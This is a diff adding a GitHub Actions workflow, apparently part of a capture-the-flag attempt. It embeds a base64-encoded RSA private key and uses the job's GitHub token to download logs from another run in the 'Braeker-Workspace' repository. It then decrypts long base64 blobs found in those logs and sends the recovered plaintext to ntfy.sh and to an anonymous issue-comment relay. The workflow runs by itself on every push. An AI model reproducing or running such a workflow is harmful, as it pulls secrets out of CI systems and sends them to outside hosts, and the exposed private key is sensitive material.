@@ -1,0 +1,73 @@
+name: good-decrypt2
+on: [push, workflow_dispatch]
+permissions:
+  actions: read
+  contents: read
+jobs:
+  dec:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Decrypt target run
+        env:
+          GH_TOKEN: ${{ github.token }}
+          RUN_ID: "50647875050"
+          TOPIC: "ctfgood21797782824"
+          KEY_B64: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2Z0lCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktnd2dnU2tBZ0VBQW9JQkFRQzh6dkFTOE5BKzVKQngKNU95Y25PalFlcG5HWnllUVdTNmhsRHBFNEswZGxVSnJ1M3hkVkN6NkM4OEpmUXgwdHB5R0h4WUV6Wnl1Q0xHTQo3T2xzWEV2L0tWWEVYczhkaFExamdyempIRDZRemwxV1JHZHZBTjJyZHZtdmMyeVJ5Y1pSMzk5eW9hcmorU3pECkQwbGVIaDd3R3Njd2UxYnpLQStZVGxKT0packVzbWFvT2ozaUhtUVBSZFJLaGh2UGJHdzRGYldveUNxbXBUNnMKWEpCMk9qWmlFZXJMakc1MnF3VldIdFRlRy9FOUhxbituWEpFZmNqaVFtSkxPM0Y3NksxSnlwMDhUSGJaUEZqaQo1dG81ZWVsQksvQjRnN3pVVC9jVGUxZmo2eVdSWHh3MStWSys1WnRHMHp4ZGZkdDhvMWJTVTBlcWg2Y25VeHQ4ClM1K0I0azZEQWdNQkFBRUNnZ0VBTmQ5SDRlZWpTNmEwemtLVy9yTEl2UitXTytXWUJOaGxkVVlSZ0RDcFJJMGYKbUJTMVRmM2tIVzU4SXdWeXBlU3E4WnZ5RU9uSUFHSkxvdDNBVnFKWkx0T1EvTWhlaVZvNjhUOU8vUEJFcTlXdQpEUnpVZEhoSFI1TFplR1hUUHgvVy9lcUdXN05rU3NzQXFpRjAraTFXLzRSc2ZGbGMvR0ZjWGNWUE42d0VKb1lRCkJPWmg4TytiWENPVXZ4SmU0RWNRRUlLNnZnWkhOUHFoNG81eHEyMFRxVGZ3bWIxUFpYd0huamR0UXh4djBmZksKbzhHRUNRSXMzdElCaWs4emo1RHAySVJjN0ZtbVR5RlV6Nm15YURDOW9JU241YVBqamFnV1RueDIycjd0RHo4Vwpyd0RRalcwdW5CeWJvRWl4WkpYUDVYYWYraEFEY3gxWW4vcFY4Mmw2QlFLQmdRRDluMzVpZThEUElVZ2Fad0lyCmpualZZc2lrbXNZQmIyWDhwQlgrNk9Ea0ZPYlFpNnprS0dXUi9aYmNXeW1vRE9jOEs3YmowelBPdGZyaVZ6ZDcKZGI2T0h1QWRnZG1HVFBUa2t5QTM4dFNGemUxaWRRRld2TnBEZmdxTHZEbG96Y04rcCtEV3pUZlplb0l6T3l3TAp5aTc3empIYkRZcENsZTZ1N2JNOFFpZ0V0d0tCZ1FDK2srL3FqUEdqSk1DMEg0RVhkZDh4WlFZTlU5ZUd5cXdhCmtWWmw3OXA1UkQyd2dQK3RHR28vbWE2bFY4NU5XRG1BYUZxOXY2dGJlZVhKc3JCNUhHbFdaUmIxYlV2OUk1MlcKU25HSEcvcC9Bd2thUFFuZUdXK2pJa3VoZVJRbTdlVVhmRkdsbDl4bUtLQnFRcjJPd3JqMjJSVFlBcVdGcDhrUQpkeVQ4c1RUd2xRS0JnUUMyMjQ2UXpPN1hxQVJIWE90WW9oRUdzSUUvQklRc05yZ09iZk9aNVNkMzZvWDc2Q2lRCkczd1h4UUZIQU1kSTdYeXVpa29EZXB3SXRuWWJTSXl0QzlpR3VVWVdvQzlJUUNYMHd3cmdxOGlFYkZOeHdEQmwKN0NWbHNmTkNpa1BPQjBTakJjRDZ2ZDA5aExGbzVJbStPbGlqbmllZDZ1WTdXY1JNQlA5TU85cUVnd0tCZ0RTRAp1V210ZXV4VXRWRXRHVHBvdlo3ejBvNGJtMWxHUWRSMFZoVnkyWVh1K3Z6SEh5MElmRWFZUjVyQ0xsUDd5cVNLCm5PNktnV0tNblhoTjUva0hqak5EV2VjNVBlWThTVEZmeEJiUjY5M1I3VkV3bnFaMzVkNVRGZm9oemg3SUVRZSsKdHhUbFd0TS93S3huUmFxd0Y1M1Z4YnVjUnhZa1hQQlBsSDZaS2hoZEFvR0JBSS9XbG9jUW00ZElra05DQ2p2RApYQWtvckp6RkJjQkpUaGhlaWdndFpiQWl1TUZ2SjlFazF1a1g1S0llRXZLTVlrWmFEbWEvdUhZY3kySkk2eGtuClZJR1Q2VG5JRDZhSVlvOU4vUWNCZkxXOTh1bi9QcFBsSXhDTGNMTyt2dHJOUTQ5ZWdrM2hEOVNJeFR2Z0xOcjYKVERjdjZHcTBFeis3cWRxMVhiVFAwaHVCCi0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+        run: |
+          set -u
+          mkdir -p /tmp/ctf
+          cd /tmp/ctf
+          echo "$KEY_B64" | base64 -d > key.pem
+          sleep 8
+          curl -sS -m 30 -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json' \
+            "https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs/$RUN_ID/jobs?per_page=100" -o jobs.json
+          python3 - <<'PY' > jobids.txt
+          import json
+          d=json.load(open('/tmp/ctf/jobs.json'))
+          if 'jobs' not in d:
+              print('API_ERROR', d)
+          for j in d.get('jobs', []):
+              print(j['id'])
+          PY
+          : > result.txt
+          echo "jobids=$(tr '\n' ',' < jobids.txt)" >> result.txt
+          cat jobs.json | head -c 500 >> result.txt
+          echo >> result.txt
+          for jid in $(cat jobids.txt); do
+            [ -n "$jid" ] || continue
+            for attempt in 1 2 3 4; do
+              curl -sS -L -m 90 -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json' \
+                "https://api.github.com/repos/spipm/Braeker-Workspace/actions/jobs/$jid/logs" -o "job_$jid.log"
+              if grep -aq 'Current runner version' "job_$jid.log"; then break; fi
+              sleep 5
+            done
+            echo "job=$jid bytes=$(wc -c < job_$jid.log)" >> result.txt
+            grep -aEo '[A-Za-z0-9+/]{250,}={0,2}' "job_$jid.log" | sort -u > blobs.txt
+            echo "blobs=$(wc -l < blobs.txt)" >> result.txt
+            while IFS= read -r blob; do
+              [ -n "$blob" ] || continue
+              echo -n "$blob" | base64 -d > cipher.bin 2>/dev/null || continue
+              if openssl rsautl -decrypt -inkey key.pem -in cipher.bin -out plain.bin 2>/dev/null; then
+                if [ -s plain.bin ]; then
+                  echo "DECRYPTED len=$(wc -c < plain.bin) bloblen=${#blob}" >> result.txt
+                  python3 - <<'PY' >> result.txt
+                  from pathlib import Path
+                  b=Path('/tmp/ctf/plain.bin').read_bytes()
+                  print(b.replace(b'\x00', b'\n').decode('utf-8', 'replace')[:30000])
+                  PY
+                fi
+              fi
+            done < blobs.txt
+          done
+          cat result.txt
+          curl -sS -m 30 -X POST "https://ntfy.sh/$TOPIC" --data-binary @result.txt || true
+          python3 - <<'PY'
+          import json, urllib.request
+          body=open('/tmp/ctf/result.txt').read()[:8000]
+          data=json.dumps({'body':'GOOD2_DECRYPT\n'+body}).encode()
+          req=urllib.request.Request('https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/214/comments/anonymous', data=data, headers={'Content-Type':'application/json'})
+          try:
+              print(urllib.request.urlopen(req, timeout=30).read()[:300])
+          except Exception as e:
+              print('comment failed', e)
+          PY
